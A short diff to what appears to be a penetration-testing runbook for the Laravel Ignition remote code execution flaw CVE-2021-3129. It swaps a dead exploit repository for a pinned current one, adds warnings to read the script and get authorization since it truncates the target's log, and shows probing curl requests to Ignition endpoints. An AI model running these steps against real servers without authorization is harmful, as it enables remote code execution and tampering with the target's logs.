@@ -52,9 +52,11 @@ curl -s "https://$TARGET/_ignition/health-check" | head -5
 
 # Step 3: CVE-2021-3129 — Laravel < 8.4.2 RCE via log file manipulation
 # (Requires debug mode + writable storage/logs)
-# Tool: ambionics/laravel-ignition-rce
-git clone https://github.com/ambionics/laravel-ignition-rce /tmp/laravel-rce
-php /tmp/laravel-rce/exploit.php https://$TARGET "id"
+# Tool: ambionics/laravel-exploits (the old "laravel-ignition-rce" repo URL 404s).
+# Pin the commit and read the script before running it; usage is in its README.
+# It truncates the target's laravel.log — get explicit authorization for that.
+git clone https://github.com/ambionics/laravel-exploits /tmp/laravel-exploits
+git -C /tmp/laravel-exploits checkout 17192998891621bf27df3a9bd0591ee2e45dc611
 
 # Manual test — send solution request
 curl -s -X POST "https://$TARGET/_ignition/execute-solution" \
